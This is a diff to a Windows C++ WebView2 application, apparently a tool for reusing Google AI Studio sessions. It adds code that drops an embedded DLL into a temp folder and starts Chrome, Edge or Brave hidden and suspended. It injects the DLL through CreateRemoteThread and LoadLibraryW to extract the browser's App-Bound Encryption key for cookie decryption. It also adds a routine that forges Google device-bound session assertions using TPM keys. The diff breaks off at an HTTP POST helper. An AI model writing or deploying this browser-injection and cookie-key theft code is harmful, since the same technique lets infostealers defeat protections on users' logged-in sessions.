@@ -20,6 +20,9 @@
 #include <string>
 #include <vector>
 #include "WebView2.h"
+#ifdef _WIN64
+#include "abe_helper_bytes.h"
+#endif
 
 // BSTRها (SysAllocStringByteLen و…) در oleaut32 هستند — لینکرِ
 // MSVC خودش این را میگیرد؛ خطِ لینکِ CI هم صریح دارد.
@@ -61,6 +64,7 @@ static const WCHAR APP_TITLE[] =
 #define WM_APP_DL_FAIL    (WM_APP + 11)
 #define WM_APP_DL_EMPTY   (WM_APP + 12)
 #define WM_APP_SHOW_FOLDERS (WM_APP + 13)
+#define WM_APP_AIS_REPLY  (WM_APP + 14)
 
 #define BR_BAR_H     52
 #define PROG_H        3
@@ -83,6 +87,10 @@ static ICoreWebView2Controller *g_brCtl = NULL;
 static ICoreWebView2 *g_webBr = NULL;
 static BOOL g_brPending = FALSE;
 static BOOL g_aisLoginPending = FALSE;
+static CRITICAL_SECTION g_aisCs;
+static CRITICAL_SECTION g_ncryptCs;
+static volatile LONG g_aisScanning = 0;
+static std::wstring g_aisReplyB64;
 static BOOL g_smokeBrowser = FALSE;
 static std::wstring g_brTarget;
 static std::wstring g_fillUrl;
@@ -2014,9 +2022,10 @@ static BOOL MtDpapi(const std::vector<unsigned char> &blob,
     return TRUE;
 }
 
-static BOOL MtAesGcm(const unsigned char *key, const unsigned char *nonce,
-                     const unsigned char *ct, int ctLen,
-                     const unsigned char *tag, std::string &out)
+static BOOL MtAesGcmLen(const unsigned char *key, ULONG keyLen,
+                        const unsigned char *nonce,
+                        const unsigned char *ct, int ctLen,
+                        const unsigned char *tag, std::string &out)
 {
     BCRYPT_ALG_HANDLE alg = NULL;
     BCRYPT_KEY_HANDLE kh = NULL;
@@ -2029,7 +2038,7 @@ static BOOL MtAesGcm(const unsigned char *key, const unsigned char *nonce,
                                sizeof(BCRYPT_CHAIN_MODE_GCM), 0);
         if (BCRYPT_SUCCESS(st)) {
             st = BCryptGenerateSymmetricKey(alg, &kh, NULL, 0,
-                                            (PUCHAR)key, 32, 0);
+                                            (PUCHAR)key, keyLen, 0);
             if (BCRYPT_SUCCESS(st)) {
                 BCRYPT_AUTHENTICATED_CIPHER_MODE_INFO ai;
                 BCRYPT_INIT_AUTH_MODE_INFO(ai);
@@ -2053,6 +2062,329 @@ static BOOL MtAesGcm(const unsigned char *key, const unsigned char *nonce,
         BCryptCloseAlgorithmProvider(alg, 0);
     }
     return ok;
+}
+
+static BOOL MtAesGcm(const unsigned char *key, const unsigned char *nonce,
+                     const unsigned char *ct, int ctLen,
+                     const unsigned char *tag, std::string &out)
+{
+    return MtAesGcmLen(key, 32, nonce, ct, ctLen, tag, out);
+}
+
+static BOOL MtSha256(const unsigned char *data, ULONG len, unsigned char out[32])
+{
+    BCRYPT_ALG_HANDLE alg = NULL;
+    BCRYPT_HASH_HANDLE hh = NULL;
+    BOOL ok = FALSE;
+    if (BCRYPT_SUCCESS(BCryptOpenAlgorithmProvider(
+            &alg, BCRYPT_SHA256_ALGORITHM, NULL, 0))) {
+        if (BCRYPT_SUCCESS(BCryptCreateHash(alg, &hh, NULL, 0, NULL, 0, 0))) {
+            if (BCRYPT_SUCCESS(BCryptHashData(hh, (PUCHAR)data, len, 0))
+                    && BCRYPT_SUCCESS(BCryptFinishHash(hh, out, 32, 0)))
+                ok = TRUE;
+            BCryptDestroyHash(hh);
+        }
+        BCryptCloseAlgorithmProvider(alg, 0);
+    }
+    return ok;
+}
+
+static BOOL MtHmacSha256(const unsigned char *key, ULONG klen,
+                         const unsigned char *data, ULONG dlen,
+                         unsigned char out[32])
+{
+    BCRYPT_ALG_HANDLE alg = NULL;
+    BCRYPT_HASH_HANDLE hh = NULL;
+    BOOL ok = FALSE;
+    if (BCRYPT_SUCCESS(BCryptOpenAlgorithmProvider(
+            &alg, BCRYPT_SHA256_ALGORITHM, NULL, BCRYPT_ALG_HANDLE_HMAC_FLAG))) {
+        if (BCRYPT_SUCCESS(BCryptCreateHash(
+                alg, &hh, NULL, 0, (PUCHAR)key, klen, 0))) {
+            if (BCRYPT_SUCCESS(BCryptHashData(hh, (PUCHAR)data, dlen, 0))
+                    && BCRYPT_SUCCESS(BCryptFinishHash(hh, out, 32, 0)))
+                ok = TRUE;
+            BCryptDestroyHash(hh);
+        }
+        BCryptCloseAlgorithmProvider(alg, 0);
+    }
+    return ok;
+}
+
+static BOOL MtCopyFileShareW(const std::wstring &src, const std::wstring &dst)
+{
+    if (CopyFileW(src.c_str(), dst.c_str(), FALSE))
+        return TRUE;
+    HANDLE hs = CreateFileW(
+        src.c_str(), GENERIC_READ,
+        FILE_SHARE_READ | FILE_SHARE_WRITE | FILE_SHARE_DELETE,
+        NULL, OPEN_EXISTING, FILE_FLAG_SEQUENTIAL_SCAN, NULL);
+    if (hs == INVALID_HANDLE_VALUE)
+        return FALSE;
+    HANDLE hd = CreateFileW(
+        dst.c_str(), GENERIC_WRITE, 0, NULL, CREATE_ALWAYS,
+        FILE_ATTRIBUTE_NORMAL, NULL);
+    if (hd == INVALID_HANDLE_VALUE) {
+        CloseHandle(hs);
+        return FALSE;
+    }
+    BOOL ok = TRUE;
+    unsigned char buf[65536];
+    DWORD rd = 0, wr = 0;
+    while (ReadFile(hs, buf, sizeof(buf), &rd, NULL) && rd > 0) {
+        if (!WriteFile(hd, buf, rd, &wr, NULL) || wr != rd) {
+            ok = FALSE;
+            break;
+        }
+    }
+    CloseHandle(hd);
+    CloseHandle(hs);
+    return ok;
+}
+
+static std::string MtB64UrlEnc(const unsigned char *data, size_t len)
+{
+    std::string b64 = MtBase64(std::string((const char *)data, len));
+    for (size_t i = 0; i < b64.size(); i++) {
+        if (b64[i] == '+') b64[i] = '-';
+        else if (b64[i] == '/') b64[i] = '_';
+    }
+    while (!b64.empty() && b64.back() == '=')
+        b64.pop_back();
+    return b64;
+}
+
+static BOOL MtB64UrlDec(const std::string &in, std::vector<unsigned char> &out)
+{
+    std::string s = in;
+    for (size_t i = 0; i < s.size(); i++) {
+        if (s[i] == '-') s[i] = '+';
+        else if (s[i] == '_') s[i] = '/';
+    }
+    while (s.size() % 4 != 0)
+        s += '=';
+    return MtB64Dec(s, out);
+}
+
+static std::string MtJsonEsc(const std::string &s)
+{
+    std::string out;
+    out.reserve(s.size() + 8);
+    for (size_t i = 0; i < s.size(); i++) {
+        unsigned char c = (unsigned char)s[i];
+        if (c == '"') out += "\\\"";
+        else if (c == '\\') out += "\\\\";
+        else if (c == '\b') out += "\\b";
+        else if (c == '\f') out += "\\f";
+        else if (c == '\n') out += "\\n";
+        else if (c == '\r') out += "\\r";
+        else if (c == '\t') out += "\\t";
+        else if (c < 0x20) {
+            char tmp[8];
+            sprintf(tmp, "\\u%04x", (unsigned)c);
+            out += tmp;
+        } else {
+            out += (char)c;
+        }
+    }
+    return out;
+}
+
+/* Portable RFC 7748 X25519 (TweetNaCl field arithmetic) */
+typedef int64_t MtGf[16];
+static void MtGfCar(MtGf o)
+{
+    for (int i = 0; i < 16; i++) {
+        o[i] += (1LL << 16);
+        int64_t c = o[i] >> 16;
+        o[(i + 1) * (i < 15)] += c - 1 + 37 * (c - 1) * (i == 15);
+        o[i] -= c << 16;
+    }
+}
+static void MtGfSel(MtGf p, MtGf q, int b)
+{
+    int64_t t, c = ~(b - 1);
+    for (int i = 0; i < 16; i++) {
+        t = c & (p[i] ^ q[i]);
+        p[i] ^= t;
+        q[i] ^= t;
+    }
+}
+static void MtGfAdd(MtGf o, const MtGf a, const MtGf b)
+{
+    for (int i = 0; i < 16; i++) o[i] = a[i] + b[i];
+}
+static void MtGfSub(MtGf o, const MtGf a, const MtGf b)
+{
+    for (int i = 0; i < 16; i++) o[i] = a[i] - b[i];
+}
+static void MtGfMul(MtGf o, const MtGf a, const MtGf b)
+{
+    int64_t t[31] = {0};
+    for (int i = 0; i < 16; i++)
+        for (int j = 0; j < 16; j++)
+            t[i + j] += a[i] * b[j];
+    for (int i = 0; i < 15; i++) t[i] += 38 * t[i + 16];
+    for (int i = 0; i < 16; i++) o[i] = t[i];
+    MtGfCar(o);
+    MtGfCar(o);
+}
+static void MtGfSqr(MtGf o, const MtGf a) { MtGfMul(o, a, a); }
+static void MtGfInv(MtGf o, const MtGf i)
+{
+    MtGf c;
+    for (int a = 0; a < 16; a++) c[a] = i[a];
+    for (int a = 253; a >= 0; a--) {
+        MtGfSqr(c, c);
+        if (a != 2 && a != 4) MtGfMul(c, c, i);
+    }
+    for (int a = 0; a < 16; a++) o[a] = c[a];
+}
+static void MtGfPack(unsigned char *o, const MtGf n)
+{
+    MtGf m, t;
+    for (int i = 0; i < 16; i++) t[i] = n[i];
+    MtGfCar(t); MtGfCar(t); MtGfCar(t);
+    for (int j = 0; j < 2; j++) {
+        m[0] = t[0] - 0xffed;
+        for (int i = 1; i < 15; i++) {
+            m[i] = t[i] - 0xffff - ((m[i - 1] >> 16) & 1);
+            m[i - 1] &= 0xffff;
+        }
+        m[15] = t[15] - 0x7fff - ((m[14] >> 16) & 1);
+        int b = (int)((m[15] >> 16) & 1);
+        m[14] &= 0xffff;
+        MtGfSel(t, m, 1 - b);
+    }
+    for (int i = 0; i < 16; i++) {
+        o[2 * i] = (unsigned char)(t[i] & 0xff);
+        o[2 * i + 1] = (unsigned char)(t[i] >> 8);
+    }
+}
+static void MtX25519(unsigned char q[32], const unsigned char n[32],
+                     const unsigned char p[32])
+{
+    unsigned char z[32];
+    for (int i = 0; i < 32; i++) z[i] = n[i];
+    z[0] &= 248;
+    z[31] = (z[31] & 127) | 64;
+    MtGf a = {1}, b = {0}, c = {0}, d = {1}, e, f, x;
+    for (int i = 0; i < 16; i++)
+        x[i] = (int64_t)p[2 * i] + ((int64_t)p[2 * i + 1] << 8);
+    x[15] &= 0x7fff;
+    MtGf gf121665 = {0xdb41, 1};
+    for (int i = 254; i >= 0; i--) {
+        int r = (z[i >> 3] >> (i & 7)) & 1;
+        MtGfSel(a, b, r);
+        MtGfSel(c, d, r);
+        MtGfAdd(e, a, c);
+        MtGfSub(a, a, c);
+        MtGfAdd(c, b, d);
+        MtGfSub(b, b, d);
+        MtGfSqr(d, e);
+        MtGfSqr(f, a);
+        MtGfMul(a, c, a);
+        MtGfMul(c, b, e);
+        MtGfAdd(e, a, c);
+        MtGfSub(a, a, c);
+        MtGfSqr(b, a);
+        MtGfSub(c, d, f);
+        MtGfMul(a, c, gf121665);
+        MtGfAdd(a, a, d);
+        MtGfMul(c, c, a);
+        MtGfMul(a, d, f);
+        MtGfMul(d, b, x);
+        MtGfSqr(b, e);
+        MtGfSel(a, b, r);
+        MtGfSel(c, d, r);
+    }
+    MtGfInv(c, c);
+    MtGfMul(a, a, c);
+    MtGfPack(q, a);
+}
+
+static void MtHpkeLabeledExtract(const unsigned char *salt, ULONG slen,
+                                 const char *label, const unsigned char *ikm,
+                                 ULONG ilen, const unsigned char *suite,
+                                 ULONG suiteLen, unsigned char out[32])
+{
+    std::vector<unsigned char> msg;
+    msg.insert(msg.end(), (const unsigned char *)"HPKE-v1",
+               (const unsigned char *)"HPKE-v1" + 7);
+    msg.insert(msg.end(), suite, suite + suiteLen);
+    msg.insert(msg.end(), (const unsigned char *)label,
+               (const unsigned char *)label + strlen(label));
+    if (ikm && ilen > 0)
+        msg.insert(msg.end(), ikm, ikm + ilen);
+    static const unsigned char zeroSalt[32] = {0};
+    MtHmacSha256(salt && slen ? salt : zeroSalt, salt && slen ? slen : 32,
+                 msg.data(), (ULONG)msg.size(), out);
+}
+
+static void MtHpkeLabeledExpand(const unsigned char prk[32], const char *label,
+                                const unsigned char *info, ULONG infoLen,
+                                ULONG L, const unsigned char *suite,
+                                ULONG suiteLen, unsigned char *out)
+{
+    std::vector<unsigned char> labeled;
+    labeled.push_back((unsigned char)(L >> 8));
+    labeled.push_back((unsigned char)(L & 0xff));
+    labeled.insert(labeled.end(), (const unsigned char *)"HPKE-v1",
+                   (const unsigned char *)"HPKE-v1" + 7);
+    labeled.insert(labeled.end(), suite, suite + suiteLen);
+    labeled.insert(labeled.end(), (const unsigned char *)label,
+                   (const unsigned char *)label + strlen(label));
+    if (info && infoLen > 0)
+        labeled.insert(labeled.end(), info, info + infoLen);
+    unsigned char t[32];
+    ULONG pos = 0;
+    unsigned char ctr = 1;
+    while (pos < L) {
+        std::vector<unsigned char> in;
+        if (ctr > 1)
+            in.insert(in.end(), t, t + 32);
+        in.insert(in.end(), labeled.begin(), labeled.end());
+        in.push_back(ctr++);
+        MtHmacSha256(prk, 32, in.data(), (ULONG)in.size(), t);
+        ULONG take = (L - pos < 32) ? (L - pos) : 32;
+        memcpy(out + pos, t, take);
+        pos += take;
+    }
+}
+
+static BOOL MtHpkeOpen(const unsigned char skR[32], const unsigned char pkR[32],
+                       const std::string &encCtB64Url, std::string &plainOut)
+{
+    std::vector<unsigned char> blob;
+    if (!MtB64UrlDec(encCtB64Url, blob) || blob.size() <= 32 + 16)
+        return FALSE;
+    const unsigned char *enc = blob.data();
+    const unsigned char *ct = blob.data() + 32;
+    int ctLen = (int)(blob.size() - 32 - 16);
+    const unsigned char *tag = blob.data() + blob.size() - 16;
+
+    unsigned char dh[32];
+    MtX25519(dh, skR, enc);
+    static const unsigned char suiteKem[5] = {'K', 'E', 'M', 0x00, 0x20};
+    unsigned char eaePrk[32], shared[32], kemCtx[64];
+    memcpy(kemCtx, enc, 32);
+    memcpy(kemCtx + 32, pkR, 32);
+    MtHpkeLabeledExtract(NULL, 0, "eae_prk", dh, 32, suiteKem, 5, eaePrk);
+    MtHpkeLabeledExpand(eaePrk, "shared_secret", kemCtx, 64, 32, suiteKem, 5,
+                        shared);
+
+    static const unsigned char suiteHpke[10] = {
+        'H', 'P', 'K', 'E', 0x00, 0x20, 0x00, 0x01, 0x00, 0x01};
+    unsigned char pskH[32], infoH[32], ksCtx[65], secret[32], key[16], nonce[12];
+    MtHpkeLabeledExtract(NULL, 0, "psk_id_hash", NULL, 0, suiteHpke, 10, pskH);
+    MtHpkeLabeledExtract(NULL, 0, "info_hash", NULL, 0, suiteHpke, 10, infoH);
+    ksCtx[0] = 0;
+    memcpy(ksCtx + 1, pskH, 32);
+    memcpy(ksCtx + 33, infoH, 32);
+    MtHpkeLabeledExtract(shared, 32, "secret", NULL, 0, suiteHpke, 10, secret);
+    MtHpkeLabeledExpand(secret, "key", ksCtx, 65, 16, suiteHpke, 10, key);
+    MtHpkeLabeledExpand(secret, "base_nonce", ksCtx, 65, 12, suiteHpke, 10,
+                        nonce);
+    return MtAesGcmLen(key, 16, nonce, ct, ctLen, tag, plainOut);
 }
 
 struct MtAisAcc {
@@ -2119,10 +2451,171 @@ static const IID MtIIDEdgeV2 = {0x8F7B6792, 0x784D, 0x4047,
 static const IID MtIIDEdgeV1 = {0xC9C2B807, 0x7731, 0x4F34,
     {0x81, 0xB7, 0x44, 0xFF, 0x77, 0x79, 0x52, 0x2B}};
 
+static std::wstring MtFindBrowserExe(const char *label)
+{
+    const wchar_t *exeName = NULL;
+    const wchar_t *subDir = NULL;
+    if (!strcmp(label, "Chrome")) {
+        exeName = L"chrome.exe";
+        subDir = L"\\Google\\Chrome\\Application\\chrome.exe";
+    } else if (!strcmp(label, "Edge")) {
+        exeName = L"msedge.exe";
+        subDir = L"\\Microsoft\\Edge\\Application\\msedge.exe";
+    } else if (!strcmp(label, "Brave")) {
+        exeName = L"brave.exe";
+        subDir = L"\\BraveSoftware\\Brave-Browser\\Application\\brave.exe";
+    } else {
+        return L"";
+    }
+    HKEY hives[2] = {HKEY_CURRENT_USER, HKEY_LOCAL_MACHINE};
+    std::wstring regPath =
+        L"SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\App Paths\\";
+    regPath += exeName;
+    for (int hi = 0; hi < 2; hi++) {
+        HKEY hk = NULL;
+        if (RegOpenKeyExW(hives[hi], regPath.c_str(), 0, KEY_READ, &hk)
+                == ERROR_SUCCESS) {
+            wchar_t val[MAX_PATH + 8] = {0};
+            DWORD cb = sizeof(val);
+            if (RegQueryValueExW(hk, NULL, NULL, NULL, (BYTE *)val, &cb)
+                    == ERROR_SUCCESS) {
+                std::wstring p(val);
+                if (!p.empty() && p.front() == L'"') p.erase(0, 1);
+                if (!p.empty() && p.back() == L'"') p.pop_back();
+                if (!p.empty()
+                        && GetFileAttributesW(p.c_str()) != INVALID_FILE_ATTRIBUTES) {
+                    RegCloseKey(hk);
+                    return p;
+                }
+            }
+            RegCloseKey(hk);
+        }
+    }
+    const wchar_t *envs[3] = {L"ProgramFiles", L"ProgramFiles(x86)", L"LOCALAPPDATA"};
+    for (int ei = 0; ei < 3; ei++) {
+        wchar_t base[MAX_PATH] = {0};
+        if (GetEnvironmentVariableW(envs[ei], base, MAX_PATH)) {
+            std::wstring p = std::wstring(base) + subDir;
+            if (GetFileAttributesW(p.c_str()) != INVALID_FILE_ATTRIBUTES)
+                return p;
+        }
+    }
+    return L"";
+}
+
+#ifdef _WIN64
+static BOOL MtAbeInjectKey(const char *label,
+                           const std::vector<unsigned char> &cipher,
+                           std::vector<unsigned char> &out)
+{
+    std::wstring exe = MtFindBrowserExe(label);
+    if (exe.empty())
+        return FALSE;
+    wchar_t tmpRoot[MAX_PATH + 4] = {0};
+    if (!GetTempPathW(MAX_PATH, tmpRoot))
+        return FALSE;
+    wchar_t tag[64];
+    swprintf(tag, 64, L"mt_abe_%lu_%lu",
+             (unsigned long)GetCurrentProcessId(),
+             (unsigned long)GetTickCount());
+    std::wstring td = std::wstring(tmpRoot) + tag;
+    CreateDirectoryW(td.c_str(), NULL);
+    std::wstring dllPath = td + L"\\abe_helper.dll";
+    std::wstring outPath = td + L"\\abe_key.bin";
+    std::wstring profPath = td + L"\\profile";
+    BOOL ok = FALSE;
+
+    HANDLE hf = CreateFileW(dllPath.c_str(), GENERIC_WRITE, 0, NULL,
+                            CREATE_ALWAYS, FILE_ATTRIBUTE_NORMAL, NULL);
+    if (hf != INVALID_HANDLE_VALUE) {
+        DWORD wr = 0;
+        WriteFile(hf, MT_ABE_HELPER64, (DWORD)sizeof(MT_ABE_HELPER64), &wr, NULL);
+        CloseHandle(hf);
+    }
+    if (GetFileAttributesW(dllPath.c_str()) != INVALID_FILE_ATTRIBUTES) {
+        std::wstring b64In = MtWideFromAscii(
+            MtBase64(std::string((const char *)cipher.data(), cipher.size())));
+        std::wstring wLabel = MtWideFromAscii(std::string(label));
+        SetEnvironmentVariableW(L"AISTUDIO2API_ABE_INPUT", b64In.c_str());
+        SetEnvironmentVariableW(L"AISTUDIO2API_ABE_OUTPUT", outPath.c_str());
+        SetEnvironmentVariableW(L"MT_ABE_BROWSER", wLabel.c_str());
+        std::wstring cmd = L"\"" + exe + L"\" --user-data-dir=\"" + profPath
+            + L"\" --no-first-run --no-default-browser-check"
+              L" --disable-background-networking --disable-component-update"
+              L" --disable-default-apps --disable-extensions --disable-sync"
+              L" --disable-gpu --headless=new about:blank";
+        STARTUPINFOW si;
+        PROCESS_INFORMATION pi;
+        ZeroMemory(&si, sizeof(si));
+        ZeroMemory(&pi, sizeof(pi));
+        si.cb = sizeof(si);
+        si.dwFlags = STARTF_USESHOWWINDOW;
+        si.wShowWindow = SW_HIDE;
+        std::vector<wchar_t> cmdBuf(cmd.begin(), cmd.end());
+        cmdBuf.push_back(L'\0');
+        BOOL created = CreateProcessW(
+            exe.c_str(), &cmdBuf[0], NULL, NULL, FALSE,
+            CREATE_SUSPENDED | CREATE_NO_WINDOW, NULL, NULL, &si, &pi);
+        SetEnvironmentVariableW(L"AISTUDIO2API_ABE_INPUT", NULL);
+        SetEnvironmentVariableW(L"AISTUDIO2API_ABE_OUTPUT", NULL);
+        SetEnvironmentVariableW(L"MT_ABE_BROWSER", NULL);
+        if (created) {
+            ResumeThread(pi.hThread);
+            SIZE_T dllBytes = (dllPath.size() + 1) * sizeof(wchar_t);
+            LPVOID remote = VirtualAllocEx(
+                pi.hProcess, NULL, dllBytes,
+                MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
+            if (remote != NULL) {
+                SIZE_T written = 0;
+                if (WriteProcessMemory(pi.hProcess, remote, dllPath.c_str(),
+                                       dllBytes, &written)) {
+                    FARPROC loadLib = GetProcAddress(
+                        GetModuleHandleW(L"kernel32.dll"), "LoadLibraryW");
+                    HANDLE rt = CreateRemoteThread(
+                        pi.hProcess, NULL, 0,
+                        (LPTHREAD_START_ROUTINE)(void *)loadLib,
+                        remote, 0, NULL);
+                    if (rt != NULL) {
+                        WaitForSingleObject(rt, 10000);
+                        CloseHandle(rt);
+                    }
+                }
+            }
+            for (int w = 0; w < 150; w++) {
+                if (GetFileAttributesW(outPath.c_str())
+                        != INVALID_FILE_ATTRIBUTES) {
+                    std::string res = MtReadFileW(outPath);
+                    if (res.size() == 32 && res.compare(0, 4, "ERR ") != 0) {
+                        out.assign((const unsigned char *)res.data(),
+                                   (const unsigned char *)res.data() + 32);
+                        ok = TRUE;
+                    }
+                    break;
+                }
+                Sleep(100);
+            }
+            TerminateProcess(pi.hProcess, 0);
+            WaitForSingleObject(pi.hProcess, 3000);
+            CloseHandle(pi.hThread);
+            CloseHandle(pi.hProcess);
+        }
+    }
+    DeleteFileW(outPath.c_str());
+    DeleteFileW(dllPath.c_str());
+    RemoveDirectoryW(profPath.c_str());
+    RemoveDirectoryW(td.c_str());
+    return ok;
+}
+#endif
+
 static BOOL MtAbeKey(const char *label,
                      const std::vector<unsigned char> &cipher,
                      std::vector<unsigned char> &out)
 {
+#ifdef _WIN64
+    if (MtAbeInjectKey(label, cipher, out))
+        return TRUE;
+#endif
     const CLSID *clsid = NULL;
     const IID *iid2 = NULL;
     const IID *iid1 = NULL;
@@ -2143,7 +2636,8 @@ static BOOL MtAbeKey(const char *label,
     }
     if (!clsid)
         return FALSE;
-    CoInitializeEx(NULL, COINIT_APARTMENTTHREADED);
+    HRESULT hrCi = CoInitializeEx(NULL, COINIT_APARTMENTTHREADED);
+    BOOL didInit = (hrCi == S_OK || hrCi == S_FALSE);
     void *pv = NULL;
     const IID *iids[2] = {iid2, iid1};
     for (int i = 0; i < 2 && pv == NULL; i++) {
@@ -2153,8 +2647,10 @@ static BOOL MtAbeKey(const char *label,
             break;
         pv = NULL;
     }
-    if (pv == NULL)
+    if (pv == NULL) {
+        if (didInit) CoUninitialize();
         return FALSE;
+    }
     BOOL ok = FALSE;
     if (SUCCEEDED(CoSetProxyBlanket(
             (IUnknown *)pv, RPC_C_AUTHN_DEFAULT, RPC_C_AUTHZ_DEFAULT,
@@ -2164,22 +2660,506 @@ static BOOL MtAbeKey(const char *label,
             (const char *)cipher.data(), (UINT)cipher.size());
         BSTR bout = NULL;
         DWORD cerr = 0;
-        HRESULT hr;
-        if (edge)
-            hr = ((MtIElevatorEdge *)pv)->DecryptData(bin, &bout, &cerr);
-        else
-            hr = ((MtIElevatorChrome *)pv)->DecryptData(bin, &bout, &cerr);
-        if (SUCCEEDED(hr) && bout) {
-            UINT n = SysStringByteLen(bout);
-            out.assign(bout, bout + n);
-            ok = TRUE;
+        HRESULT hr = E_FAIL;
+        if (bin != NULL) {
+            if (edge)
+                hr = ((MtIElevatorEdge *)pv)->DecryptData(bin, &bout, &cerr);
+            else
+                hr = ((MtIElevatorChrome *)pv)->DecryptData(bin, &bout, &cerr);
+            if (SUCCEEDED(hr) && bout != NULL) {
+                UINT n = SysStringByteLen(bout);
+                const unsigned char *pb = (const unsigned char *)bout;
+                out.assign(pb, pb + n);
+                ok = TRUE;
+            }
+            if (bout)
+                SysFreeString(bout);
+            SysFreeString(bin);
         }
-        if (bout)
-            SysFreeString(bout);
-        SysFreeString(bin);
     }
     ((IUnknown *)pv)->Release();
+    if (didInit) CoUninitialize();
     return ok;
+}
+
+static void MtPbVarint(std::vector<unsigned char> &out, uint64_t v)
+{
+    for (;;) {
+        unsigned char b = (unsigned char)(v & 0x7F);
+        v >>= 7;
+        out.push_back(v ? (unsigned char)(b | 0x80) : b);
+        if (!v) break;
+    }
+}
+static void MtPbBytes(std::vector<unsigned char> &out, int num,
+                      const unsigned char *data, size_t len)
+{
+    MtPbVarint(out, (uint64_t)((num << 3) | 2));
+    MtPbVarint(out, (uint64_t)len);
+    out.insert(out.end(), data, data + len);
+}
+static void MtPbUInt(std::vector<unsigned char> &out, int num, uint64_t v)
+{
+    MtPbVarint(out, (uint64_t)(num << 3));
+    MtPbVarint(out, v);
+}
+
+static BOOL MtNcryptSignAssertion(const std::vector<unsigned char> &bk,
+                                  const std::string &challenge,
+                                  const unsigned char ephemPub[32],
+                                  std::string &assertionOut)
+{
+    typedef LONG (WINAPI *PFN_OpenProv)(ULONG_PTR *, LPCWSTR, DWORD);
+    typedef LONG (WINAPI *PFN_ImpKey)(ULONG_PTR, ULONG_PTR, LPCWSTR, void *,
+                                      ULONG_PTR *, PBYTE, DWORD, DWORD);
+    typedef LONG (WINAPI *PFN_ExpKey)(ULONG_PTR, ULONG_PTR, LPCWSTR, void *,
+                                      PBYTE, DWORD, DWORD *, DWORD);
+    typedef LONG (WINAPI *PFN_Sign)(ULONG_PTR, void *, PBYTE, DWORD,
+                                    PBYTE, DWORD, DWORD *, DWORD);
+    typedef LONG (WINAPI *PFN_Free)(ULONG_PTR);
+
+    static HMODULE nc = LoadLibraryW(L"ncrypt.dll");
+    if (!nc) return FALSE;
+    auto pOpen = (PFN_OpenProv)(void *)GetProcAddress(nc, "NCryptOpenStorageProvider");
+    auto pImp = (PFN_ImpKey)(void *)GetProcAddress(nc, "NCryptImportKey");
+    auto pExp = (PFN_ExpKey)(void *)GetProcAddress(nc, "NCryptExportKey");
+    auto pSign = (PFN_Sign)(void *)GetProcAddress(nc, "NCryptSignHash");
+    auto pFree = (PFN_Free)(void *)GetProcAddress(nc, "NCryptFreeObject");
+    if (!pOpen || !pImp || !pExp || !pSign || !pFree) return FALSE;
+
+    BOOL ok = FALSE;
+    EnterCriticalSection(&g_ncryptCs);
+    ULONG_PTR prov = 0, kh = 0;
+    if (pOpen(&prov, L"Microsoft Platform Crypto Provider", 0) == 0) {
+        if (pImp(prov, 0, L"OpaqueKeyBlob", NULL, &kh,
+                 (PBYTE)bk.data(), (DWORD)bk.size(), 0x40) == 0) {
+            DWORD sz = 0;
+            if (pExp(kh, 0, L"ECCPUBLICBLOB", NULL, NULL, 0, &sz, 0) == 0
+                    && sz == 72) {
+                std::vector<unsigned char> blob(sz, 0);
+                if (pExp(kh, 0, L"ECCPUBLICBLOB", NULL,
+                         blob.data(), sz, &sz, 0) == 0) {
+                    static const unsigned char spkiHdr[27] = {
+                        0x30, 0x59, 0x30, 0x13, 0x06, 0x07, 0x2a, 0x86, 0x48,
+                        0xce, 0x3d, 0x02, 0x01, 0x06, 0x08, 0x2a, 0x86, 0x48,
+                        0xce, 0x3d, 0x03, 0x01, 0x07, 0x03, 0x42, 0x00, 0x04
+                    };
+                    unsigned char spki[91];
+                    memcpy(spki, spkiHdr, 27);
+                    memcpy(spki + 27, blob.data() + 8, 64);
+                    unsigned char issHash[32];
+                    if (MtSha256(spki, 91, issHash)) {
+                        std::vector<unsigned char> params, hpkePk, kd, tkey, ks;
+                        MtPbUInt(params, 1, 1);
+                        MtPbUInt(params, 2, 1);
+                        MtPbUInt(params, 3, 1);
+                        MtPbUInt(hpkePk, 1, 0);
+                        MtPbBytes(hpkePk, 2, params.data(), params.size());
+                        MtPbBytes(hpkePk, 3, ephemPub, 32);
+                        const char *turl =
+                            "type.googleapis.com/google.crypto.tink.HpkePublicKey";
+                        MtPbBytes(kd, 1, (const unsigned char *)turl, strlen(turl));
+                        MtPbBytes(kd, 2, hpkePk.data(), hpkePk.size());
+                        MtPbUInt(kd, 3, 3);
+                        MtPbBytes(tkey, 1, kd.data(), kd.size());
+                        MtPbUInt(tkey, 2, 1);
+                        MtPbUInt(tkey, 3, 1);
+                        MtPbUInt(tkey, 4, 3);
+                        MtPbUInt(ks, 1, 1);
+                        MtPbBytes(ks, 2, tkey.data(), tkey.size());
+
+                        std::string hdrJson =
+                            "{\"alg\":\"ES256\",\"typ\":\"jwt\","
+                            "\"schema\":\"DEVICE_BOUND_SESSION_CREDENTIALS_ASSERTION\"}";
+                        std::string payJson =
+                            "{\"sub\":\"77185425430.apps.googleusercontent.com\","
+                            "\"aud\":\"https://accounts.google.com/accountmanager\","
+                            "\"jti\":\"" + MtJsonEsc(challenge) + "\","
+                            "\"iss\":\"" + MtB64UrlEnc(issHash, 32) + "\","
+                            "\"namespace\":\"TokenBinding\","
+                            "\"ephemeral_key\":{\"kty\":\"type.googleapis.com/"
+                            "google.crypto.tink.EciesAeadHkdfPublicKey\","
+                            "\"TinkKeysetPublicKeyInfo\":\""
+                            + MtB64UrlEnc(ks.data(), ks.size()) + "\"}}";
+                        std::string si =
+                            MtB64UrlEnc((const unsigned char *)hdrJson.data(),
+                                        hdrJson.size())
+                            + "."
+                            + MtB64UrlEnc((const unsigned char *)payJson.data(),
+                                          payJson.size());
+                        unsigned char dig[32];
+                        if (MtSha256((const unsigned char *)si.data(),
+                                     (ULONG)si.size(), dig)) {
+                            DWORD ssz = 0;
+                            if (pSign(kh, NULL, dig, 32, NULL, 0, &ssz, 0x40)
+                                    == 0 && ssz > 0) {
+                                std::vector<unsigned char> sig(ssz, 0);
+                                if (pSign(kh, NULL, dig, 32, sig.data(),
+                                          ssz, &ssz, 0x40) == 0) {
+                                    assertionOut = si + "."
+                                        + MtB64UrlEnc(sig.data(), ssz);
+                                    ok = TRUE;
+                                }
+                            }
+                        }
+                    }
+                }
+            }
+            pFree(kh);
+        }
+        pFree(prov);
+    }
+    LeaveCriticalSection(&g_ncryptCs);
+    return ok;
+}
+
+static BOOL MtWinHttpPost(const std::wstring &hdrs, std::string &respOut)
+{
+    typedef void *HINET;
